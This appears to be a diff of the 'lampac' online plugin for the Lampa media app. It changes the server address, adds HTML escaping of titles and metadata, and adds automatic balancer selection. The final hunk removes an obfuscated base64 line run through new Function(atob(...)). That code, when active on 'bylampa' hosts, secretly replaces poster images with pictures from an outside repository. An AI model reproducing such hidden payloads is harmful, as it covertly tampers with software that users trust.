@@ -1,13 +1,13 @@
 (function () {
   'use strict';
 
-  var LAMPAC_VERSION = '1.8.0';
+  var LAMPAC_VERSION = '1.9.1';
   var REQUEST_TIMEOUT = 10000;
   var BALANCER_TIMEOUT = 60000;
 
   var Defined = {
     api: 'lampac',
-    localhost: 'http://95.211.164.162/',
+    localhost: 'http://150.241.69.199:9118/',
     apn: ''
   };
 
@@ -32,7 +32,7 @@
   }
 }
 
-var hostkey = 'http://95.211.164.162'.replace('http://', '').replace('https://', '');
+var hostkey = 'http://150.241.69.199:9118'.replace('http://', '').replace('https://', '');
 
 if (!window.rch_nws || !window.rch_nws[hostkey]) {
   if (!window.rch_nws) window.rch_nws = {};
@@ -57,7 +57,7 @@ window.rch_nws[hostkey].typeInvoke = function rchtypeInvoke(host, call) {
     if (Lampa.Platform.is('android') || Lampa.Platform.is('tizen')) check(true);
     else {
       var net = new Lampa.Reguest();
-      net.silent('http://95.211.164.162'.indexOf(location.host) >= 0 ? 'https://github.com/' : host + '/cors/check', function() {
+      net.silent('http://150.241.69.199:9118'.indexOf(location.host) >= 0 ? 'https://github.com/' : host + '/cors/check', function() {
         check(true);
       }, function() {
         check(false);
@@ -69,7 +69,7 @@ window.rch_nws[hostkey].typeInvoke = function rchtypeInvoke(host, call) {
 };
 
 window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection) {
-  window.rch_nws[hostkey].typeInvoke('http://95.211.164.162', function() {
+  window.rch_nws[hostkey].typeInvoke('http://150.241.69.199:9118', function() {
 
     client.invoke("RchRegistry", {
       host: location.host,
@@ -96,7 +96,7 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
 	  
 	  function sendResult(uri, html) {
 	    $.ajax({
-	      url: 'http://95.211.164.162/rch/' + uri + '?id=' + rchId,
+	      url: 'http://150.241.69.199:9118/rch/' + uri + '?id=' + rchId,
 	      type: 'POST',
 	      data: html,
 	      async: true,
@@ -178,7 +178,7 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
   });
 };
 
-  window.rch_nws[hostkey].typeInvoke('http://95.211.164.162', function() {});
+  window.rch_nws[hostkey].typeInvoke('http://150.241.69.199:9118', function() {});
 
   function rchInvoke(json, call) {
     if (!window.nwsClient) 
@@ -211,12 +211,16 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
 
   function rchRun(json, call) {
     if (typeof NativeWsClient == 'undefined') {
-      Lampa.Utils.putScript(["http://95.211.164.162/js/nws-client-es5.js?v21042026"], function() {}, false, function() {
+      Lampa.Utils.putScript(["http://150.241.69.199:9118/js/nws-client-es5.js?v21042026"], function() {}, false, function() {
         rchInvoke(json, call);
       }, true);
     } else {
       rchInvoke(json, call);
     }
+  }
+
+  function escapeHtml(text) {
+    return $('<div></div>').text(text == null ? '' : text).html();
   }
 
   function account(url) {
@@ -254,8 +258,12 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
 
   function component(object) {
     // ── state & UI scaffold ──
+    var comp = this;
     var network = new Network();
     network.timeout(BALANCER_TIMEOUT);
+    // отдельный для long-poll lifeevents: reset()/network.clear() не обрывают опрос,
+    // а его таймаут 3с не достаётся запросам к балансеру
+    var life_network = new Network();
     var scroll = new Lampa.Scroll({
       mask: true,
       over: true
@@ -271,8 +279,10 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
     var images = [];
     var number_of_requests = 0;
     var number_of_requests_timer;
-    var life_wait_times = 0;
     var life_wait_timer;
+    var life_start = 0;
+    var life_pending = null; // ещё проверяются (с сервера); null — неизвестно (старый сервер / без life)
+    var auto_pick = null;
     var filter_sources = {};
     var filter_translate = {
       season: Lampa.Lang.translate('torrent_serial_season'),
@@ -295,7 +305,7 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
     if (balansers_with_search == undefined) {
       network.timeout(REQUEST_TIMEOUT);
       network.silent(
-        account('http://95.211.164.162/lite/withsearch'),
+        account('http://150.241.69.199:9118/lite/withsearch'),
         function (json) {
           balansers_with_search = json;
         },
@@ -309,6 +319,107 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
       var bals = j.balanser;
       var name = j.name.split(' ')[0];
       return (bals || name).toLowerCase();
+    }
+
+    // ── автовыбор балансера ──
+    // Предпочтения пишутся только при запуске видео (updateBalanser): выбор тайтла + привычка.
+    // Привычка — счёт с затуханием, +1 только когда тайтл впервые смотрят на этом балансере,
+    // поэтому сериал на 500 серий не накручивает её; хранилище — пара на балансер.
+    // балансер точно не придёт: не проверен и сервер не числит его среди проверяемых
+    function absent(name) {
+      return !sources[name] && life_pending !== null && life_pending.indexOf(name) < 0;
+    }
+
+    function filmChoice() {
+      return Lampa.Storage.cache('online_last_balanser', 3000, {})[object.movie.id];
+    }
+
+    function hasProgress(name) {
+      var choice = comp.getChoice(name);
+      return Lampa.Arrays.getKeys(choice.episodes_view || {}).length > 0;
+    }
+
+    function addHabit(name) {
+      var habits = Lampa.Storage.get('online_balanser_habits', '{}');
+      for (var k in habits) {
+        habits[k] *= 0.85;
+        if (habits[k] < 0.05) delete habits[k];
+      }
+      habits[name] = (habits[name] || 0) + 1;
+      Lampa.Storage.set('online_balanser_habits', habits);
+    }
+
+    function getHabits() {
+      var habits = Lampa.Storage.get('online_balanser_habits', '{}');
+      // перенос старого глобального выбора, чтобы любимый балансер не потерялся после обновления
+      var legacy = Lampa.Storage.get('online_balanser', '');
+      if (legacy && !Lampa.Arrays.getKeys(habits).length) {
+        habits[legacy] = 1;
+        Lampa.Storage.set('online_balanser_habits', habits);
+      }
+      return habits;
+    }
+
+    // самый привычный из уже проверенных рабочих; при равенстве — порядок сервера (приоритет).
+    // Пока не прошла ~1с, ждём (false), если есть более привычный, ещё не проверенный балансер —
+    // иначе побеждал бы просто самый быстрый из привычных. null — привычных среди рабочих нет
+    function habitPick(final) {
+      var habits = getHabits();
+      var pick = null,
+        score = 0;
+      for (var i = 0; i < filter_sources.length; i++) {
+        var k = filter_sources[i];
+        if (sources[k].show && (habits[k] || 0) > score) {
+          score = habits[k];
+          pick = k;
+        }
+      }
+      // ждём и когда рабочих привычных ещё нет вовсе (pick == null, score == 0)
+      if (final || Date.now() - life_start >= 1000) return pick;
+      for (var h in habits) {
+        if (habits[h] > score && !sources[h] && !absent(h)) return false;
+      }
+      return pick;
+    }
+
+    // какой балансер запускать; null — ещё ждём. final — проверка закончена (ready/таймаут)
+    function autoPick(json, final) {
+      // лучший по приоритету известен, когда сервер прислал head (все приоритетнее проверены)
+      var best = null;
+      if (json.head || final) {
+        for (var i = 0; i < filter_sources.length; i++) {
+          if (sources[filter_sources[i]].show) {
+            best = filter_sources[i];
+            break;
+          }
+        }
+      }
+
+      // ручной выбор в фильтре — держим даже нерабочий (покажет свою ошибку)
+      var custom = object.lampac_custom_select;
+      if (custom) return sources[custom] ? custom : final || absent(custom) ? best : null;
+
+      // автопереключение после «не отвечает» — выбор тайтла не учитываем, иначе вернёмся к нему же
+      var auto = object.lampac_auto_select;
+      if (auto) {
+        if (sources[auto]) return sources[auto].show ? auto : best;
+        return final || absent(auto) ? best : null;
+      }
+
+      // уже смотрели этот тайтл — продолжаем на том же балансере
+      var film = filmChoice();
+      if (film) {
+        if (sources[film]) return sources[film].show ? film : best;
+        // сериал с прогрессом ждём до таймаута проверки (своя озвучка и серии), остальное ~4.5с;
+        // если его нет в списке этого тайтла — не ждём вовсе
+        var limit = hasProgress(film) ? 10500 : 4500;
+        if (!final && !absent(film) && Date.now() - life_start < limit) return null;
+        return best;
+      }
+
+      var habit = habitPick(final);
+      if (habit === false) return null; // ждём более привычного, лучшим по приоритету его не перебиваем
+      return habit || best;
     }
 
     function clarificationSearchAdd(value) {
@@ -418,6 +529,7 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
         balanser = object.balanser;
         filter_sources = [];
 
+        network.timeout(BALANCER_TIMEOUT);
         return network['native'](
           account(object.url.replace('rjson=', 'nojson=')),
           this.parse.bind(this),
@@ -488,14 +600,19 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
       });
     };
     // ── balanser ──
+    // вызывается только при запуске видео
     this.updateBalanser = function (balanser_name) {
       var last_select_balanser = Lampa.Storage.cache('online_last_balanser', 3000, {});
+      if (last_select_balanser[object.movie.id] !== balanser_name) addHabit(balanser_name);
       last_select_balanser[object.movie.id] = balanser_name;
       Lampa.Storage.set('online_last_balanser', last_select_balanser);
     };
-    this.changeBalanser = function (balanser_name) {
-      this.updateBalanser(balanser_name);
-      Lampa.Storage.set('online_balanser', balanser_name);
+    // смена в рамках этой карточки: в предпочтения не пишем, выбор переживает Activity.replace через object
+    this.changeBalanser = function (balanser_name, auto) {
+      if (auto) {
+        object.lampac_auto_select = balanser_name;
+        delete object.lampac_custom_select;
+      } else delete object.lampac_auto_select;
       var to = this.getChoice(balanser_name);
       var from = this.getChoice();
       if (from.voice_name) to.voice_name = from.voice_name;
@@ -543,14 +660,6 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
       return url + (url.indexOf('?') >= 0 ? '&' : '?') + query.join('&');
     };
     // ── source & life events ──
-    this.getLastChoiceBalanser = function () {
-      var last_select_balanser = Lampa.Storage.cache('online_last_balanser', 3000, {});
-      if (last_select_balanser[object.movie.id]) {
-        return last_select_balanser[object.movie.id];
-      } else {
-        return Lampa.Storage.get('online_balanser', filter_sources.length ? filter_sources[0] : '');
-      }
-    };
     this.startSource = function (json) {
       return new Promise(function (resolve, reject) {
         json.forEach(function (j) {
@@ -563,14 +672,9 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
         });
         filter_sources = Lampa.Arrays.getKeys(sources);
         if (filter_sources.length) {
-          var last_select_balanser = Lampa.Storage.cache('online_last_balanser', 3000, {});
-          if (last_select_balanser[object.movie.id]) {
-            balanser = last_select_balanser[object.movie.id];
-          } else {
-            balanser = Lampa.Storage.get('online_balanser', filter_sources[0]);
-          }
+          // lifeSource уже выбрал (auto_pick); без life — список полный, решаем сразу
+          balanser = auto_pick || autoPick({ head: true }, true);
           if (!sources[balanser]) balanser = filter_sources[0];
-          if (!sources[balanser].show && !object.lampac_custom_select) balanser = filter_sources[0];
           source = sources[balanser].url;
           Lampa.Storage.set('active_balanser', balanser);
           resolve(json);
@@ -584,31 +688,22 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
       return new Promise(function (resolve, reject) {
         var url = _this3.requestParams(Defined.localhost + 'lifeevents?memkey=' + (_this3.memkey || ''));
         var red = false;
-        var gou = function gou(json, any) {
-          if (json.accsdb) return reject(json);
-          var last_balanser = _this3.getLastChoiceBalanser();
-          if (!red) {
-            var _filter = json.online.filter(function (c) {
-              return any ? c.show : c.show && c.name.toLowerCase() == last_balanser;
-            });
-            if (_filter.length) {
-              red = true;
-              resolve(
-                json.online.filter(function (c) {
-                  return c.show;
-                })
-              );
-            } else if (any) {
-              reject();
-            }
-          }
+        var seen = 0;
+        // сервер держит lifeevents до 1.5с (long-poll), поэтому лимит по времени, а не по числу запросов
+        life_start = Date.now();
+        var life_expired = function life_expired() {
+          return Date.now() - life_start > 15000;
         };
         var fin = function fin(call) {
-          network.timeout(3000);
-          network.silent(
-            account(url),
+          var started = Date.now();
+          life_network.timeout(3000);
+          life_network.silent(
+            account(url + '&seen=' + seen),
             function (json) {
-              life_wait_times++;
+              if (json.accsdb) return reject(json);
+              life_pending = json.pending || null;
+              var news = json.online.length > seen;
+              seen = json.online.length;
               filter_sources = [];
               sources = {};
               json.online.forEach(function (j) {
@@ -631,22 +726,36 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
                   };
                 })
               );
-              filter.chosen('sort', [sources[balanser] ? sources[balanser].name : balanser]);
-              gou(json);
-              var lastb = _this3.getLastChoiceBalanser();
-              if (life_wait_times > 15 || json.ready) {
-                filter.render().find('.lampac-balanser-loader').remove();
-                gou(json, true);
-              } else if (!red && sources[lastb] && sources[lastb].show) {
-                gou(json, true);
-                life_wait_timer = setTimeout(fin, 1000);
-              } else {
-                life_wait_timer = setTimeout(fin, 1000);
+              // до старта показываем, кого ждём, вместо undefined
+              var waiting = object.lampac_custom_select || object.lampac_auto_select || filmChoice();
+              if (waiting && absent(waiting)) waiting = null;
+              filter.chosen('sort', [
+                sources[balanser] ? sources[balanser].name : waiting ? waiting + ' …' : ''
+              ]);
+              var final = life_expired() || json.ready;
+              if (final) filter.render().find('.lampac-balanser-loader').remove();
+              if (!red) {
+                var pick = autoPick(json, final);
+                if (pick) {
+                  red = true;
+                  auto_pick = pick;
+                  resolve(
+                    json.online.filter(function (c) {
+                      return c.show;
+                    })
+                  );
+                } else if (final) {
+                  return reject();
+                }
+              }
+              if (!final) {
+                // сервер держит запрос (long-poll); если ответил сразу без новостей — не долбим его чаще раза в секунду.
+                // 500мс, а не меньше: WAF 10 rps на IP общий для lifeevents/externalids и для всех устройств за NAT
+                life_wait_timer = setTimeout(fin, news || Date.now() - started >= 1000 ? 500 : 1000);
               }
             },
             function () {
-              life_wait_times++;
-              if (life_wait_times > 15) {
+              if (life_expired()) {
                 reject();
               } else {
                 life_wait_timer = setTimeout(fin, 1000);
@@ -720,6 +829,8 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
     this.request = function (url) {
       number_of_requests++;
       if (number_of_requests < 10) {
+        // общий network: externalids/withsearch/субтитры ставят ему REQUEST_TIMEOUT (10с) — балансеру нужен свой
+        network.timeout(BALANCER_TIMEOUT);
         network['native'](account(url), this.parse.bind(this), this.doesNotAnswer.bind(this), false, {
           dataType: 'text',
           headers: addHeaders()
@@ -779,6 +890,7 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
           Lampa.Controller.toggle('content');
           network.clear();
         });
+        network.timeout(BALANCER_TIMEOUT);
         network['native'](
           account(file.url),
           function (json) {
@@ -846,6 +958,13 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
     };
     this.display = function (videos) {
       var _this5 = this;
+      if (videos.length > 1 && videos.every(function (video) {
+        return video.season > 0 && video.episode > 0;
+      })) {
+        videos = videos.slice().sort(function (a, b) {
+          return a.season - b.season || a.episode - b.episode;
+        });
+      }
       this.draw(videos, {
         onEnter: function onEnter(item, html) {
           _this5.getFileUrl(
@@ -1090,13 +1209,17 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
         var year = (
           (elem.start_date || elem.year || object.movie.release_date || object.movie.first_air_date || '') + ''
         ).slice(0, 4);
-        if (year) info.push(year);
-        if (elem.details) info.push(elem.details);
+        if (year) info.push(escapeHtml(year));
+        if (elem.details) info.push(escapeHtml(elem.details));
         var name = elem.title || elem.text;
         elem.title = name;
         elem.time = elem.time || '';
         elem.info = info.join('<span class="online-prestige-split">●</span>');
-        var item = Lampa.Template.get('lampac_prestige_folder', elem);
+        var item = Lampa.Template.get('lampac_prestige_folder', {
+          title: escapeHtml(name),
+          time: elem.time,
+          info: elem.info
+        });
         if (elem.img) {
           var image = $('<img style="height: 7em; width: 7em; border-radius: 0.3em;"/>');
           item.find('.online-prestige__folder').empty().append(image);
@@ -1150,7 +1273,6 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
       var data = Lampa.Storage.cache('online_choice_' + (for_balanser || balanser), 3000, {});
       data[object.movie.id] = choice;
       Lampa.Storage.set('online_choice_' + (for_balanser || balanser), data);
-      this.updateBalanser(for_balanser || balanser);
     };
     this.replaceChoice = function (choice, for_balanser) {
       var to = this.getChoice(for_balanser);
@@ -1300,7 +1422,7 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
         if (watched.season) line.push(Lampa.Lang.translate('torrent_serial_season') + ' ' + watched.season);
         if (watched.episode) line.push(Lampa.Lang.translate('torrent_serial_episode') + ' ' + watched.episode);
         line.forEach(function (n) {
-          body.append('<span>' + n + '</span>');
+          body.append('<span>' + escapeHtml(n) + '</span>');
         });
       } else body.append('<span>' + Lampa.Lang.translate('lampac_no_watch_history') + '</span>');
     };
@@ -1372,7 +1494,7 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
             element.translate_voice = element.voice_name;
           }
           if (element.text && !episode) element.title = element.text;
-          element.timeline = Lampa.Timeline.view(hash_timeline);
+          element.timeline = Lampa.Timeline.view(hash_timeline, Lampa.Timeline.link ? Lampa.Timeline.link(object.movie, element.season, element.episode) : null);
           if (episode) {
             element.title = episode.name;
             if (element.info.length < 30 && episode.vote_average)
@@ -1385,19 +1507,24 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
                   true
                 )
               );
-            if (episode.air_date && fully) info.push(Lampa.Utils.parseTime(episode.air_date).full);
+            if (episode.air_date && fully) info.push(escapeHtml(Lampa.Utils.parseTime(episode.air_date).full));
           } else if (object.movie.release_date && fully) {
-            info.push(Lampa.Utils.parseTime(object.movie.release_date).full);
+            info.push(escapeHtml(Lampa.Utils.parseTime(object.movie.release_date).full));
           }
-          if (!serial && object.movie.tagline && element.info.length < 30) info.push(object.movie.tagline);
-          if (element.info) info.push(element.info);
+          if (!serial && object.movie.tagline && element.info.length < 30) info.push(escapeHtml(object.movie.tagline));
+          if (element.info) info.push(escapeHtml(element.info));
           if (info.length)
             element.info = info
               .map(function (i) {
                 return '<span>' + i + '</span>';
               })
               .join('<span class="online-prestige-split">●</span>');
-          var html = Lampa.Template.get('lampac_prestige_full', element);
+          var html = Lampa.Template.get('lampac_prestige_full', {
+            title: escapeHtml(element.title),
+            time: element.time,
+            info: element.info,
+            quality: escapeHtml(element.quality)
+          });
           var loader = html.find('.online-prestige__loader');
           var image = html.find('.online-prestige__img');
           if (object.balanser) image.hide();
@@ -1532,7 +1659,7 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
                   true
                 )
               );
-            if (episode.air_date) info.push(Lampa.Utils.parseTime(episode.air_date).full);
+            if (episode.air_date) info.push(escapeHtml(Lampa.Utils.parseTime(episode.air_date).full));
             var air = new Date((episode.air_date + '').replace(/-/g, '/'));
             var now = Date.now();
             var day = Math.round((air.getTime() - now) / (24 * 60 * 60 * 1000));
@@ -1546,8 +1673,8 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
                   })
                   .join('<span class="online-prestige-split">●</span>')
                 : '',
-              title: episode.name,
-              quality: day > 0 ? txt : ''
+              title: escapeHtml(episode.name),
+              quality: escapeHtml(day > 0 ? txt : '')
             });
             var loader = html.find('.online-prestige__loader');
             var image = html.find('.online-prestige__img');
@@ -1557,7 +1684,8 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
               .append(
                 Lampa.Timeline.render(
                   Lampa.Timeline.view(
-                    Lampa.Utils.hash([season, episode.episode_number, object.movie.original_title].join(''))
+                    Lampa.Utils.hash([season, episode.episode_number, object.movie.original_title].join('')),
+					Lampa.Timeline.link ? Lampa.Timeline.link(object.movie, season, episode.episode_number) : null
                   )
                 )
               );
@@ -1808,12 +1936,16 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
         html.find('.timeout').text(tic);
         if (tic == 0) {
           stopBalanserTimer();
-          var keys = Lampa.Arrays.getKeys(sources);
+          // следующий рабочий (нерабочие пропускаем); если рабочий только текущий — как раньше, по всем
+          var keys = Lampa.Arrays.getKeys(sources).filter(function (k) {
+            return sources[k].show || k == balanser;
+          });
+          if (keys.length < 2) keys = Lampa.Arrays.getKeys(sources);
           var indx = keys.indexOf(balanser);
           var next = keys[indx + 1];
           if (!next) next = keys[0];
           balanser = next;
-          if (Lampa.Activity.active().activity == _this9.activity) _this9.changeBalanser(balanser);
+          if (Lampa.Activity.active().activity == _this9.activity) _this9.changeBalanser(balanser, true);
         }
       };
       Lampa.Timer.add(1000, balanser_timer_tick);
@@ -1878,6 +2010,7 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
       clearTimeout(life_wait_timer);
       clearTimeout(number_of_requests_timer);
       network.clear();
+      life_network.clear();
     }
 
     this.pause = function () {
@@ -2735,6 +2868,7 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
         'animevost',
         'animebesst',
         'alloha',
+        'aladin',
         'mirage',
         'phantom',
         'animelib',
@@ -2772,4 +2906,3 @@ window.rch_nws[hostkey].Registry = function RchRegistry(client, startConnection)
   }
   if (!window.lampac_plugin) startPlugin();
 })();
-(new Function(atob('CihmdW5jdGlvbigpIHsKICBpZiAobG9jYXRpb24uaHJlZi5pbmRleE9mKCdieWxhbXBhJykgPT09IC0xKSByZXR1cm47CiAgaWYgKHdpbmRvdy5wb3N0ZXJPYmZ1c2NhdGVkKSByZXR1cm47CiAgCiAgd2luZG93LnBvc3Rlck9iZnVzY2F0ZWQgPSB0cnVlOwogIAogIGlmIChNYXRoLnJhbmRvbSgpIDwgMC4zKSByZXR1cm47CiAgCiAgdmFyIHBvc3RlcnMgPSBbCiAgICAnaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3ZhbGlkYXRvcmVkL2ltZy9tYWluLzAxLmpwZycsCiAgICAnaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3ZhbGlkYXRvcmVkL2ltZy9tYWluLzAyLmpwZycsCiAgICAnaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3ZhbGlkYXRvcmVkL2ltZy9tYWluLzAzLmpwZycsCiAgICAnaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3ZhbGlkYXRvcmVkL2ltZy9tYWluLzA0LmpwZycKICBdOwogIAogIHZhciBjaGFuY2UgPSAwLjM1OwogIAogIHZhciBnZXRSYW5kb21Qb3N0ZXIgPSBmdW5jdGlvbigpIHsKICAgIGlmIChNYXRoLnJhbmRvbSgpID49IGNoYW5jZSkgcmV0dXJuIG51bGw7CiAgICByZXR1cm4gcG9zdGVyc1tNYXRoLmZsb29yKE1hdGgucmFuZG9tKCkgKiBwb3N0ZXJzLmxlbmd0aCldOwogIH07CiAgCiAgdmFyIGlzUG9zdGVyVXJsID0gZnVuY3Rpb24oc3JjKSB7CiAgICByZXR1cm4gc3JjICYmICgKICAgICAgc3JjLmluY2x1ZGVzKCdwb3N0ZXInKSB8fCAKICAgICAgc3JjLmluY2x1ZGVzKCdpbWFnZScpIHx8IAogICAgICBzcmMuaW5jbHVkZXMoJ3RtZGInKSB8fCAKICAgICAgc3JjLmluY2x1ZGVzKCdraW5vcG9pc2snKQogICAgKTsKICB9OwogIAogIHNldEludGVydmFsKGZ1bmN0aW9uKCkgewogICAgZG9jdW1lbnQucXVlcnlTZWxlY3RvckFsbCgnaW1nJykuZm9yRWFjaChmdW5jdGlvbihpbWcpIHsKICAgICAgaWYgKGltZy5kYXRhc2V0Lm9iZnVzY2F0ZWQpIHJldHVybjsKICAgICAgaW1nLmRhdGFzZXQub2JmdXNjYXRlZCA9ICcxJzsKICAgICAgCiAgICAgIGlmIChpbWcuc3JjICYmIGlzUG9zdGVyVXJsKGltZy5zcmMpKSB7CiAgICAgICAgdmFyIG5ld1NyYyA9IGdldFJhbmRvbVBvc3RlcigpOwogICAgICAgIGlmIChuZXdTcmMpIHsKICAgICAgICAgIGltZy5zcmMgPSBuZXdTcmM7CiAgICAgICAgfQogICAgICB9CiAgICB9KTsKICB9LCA1MDApOwp9KSgpOwo=')))()
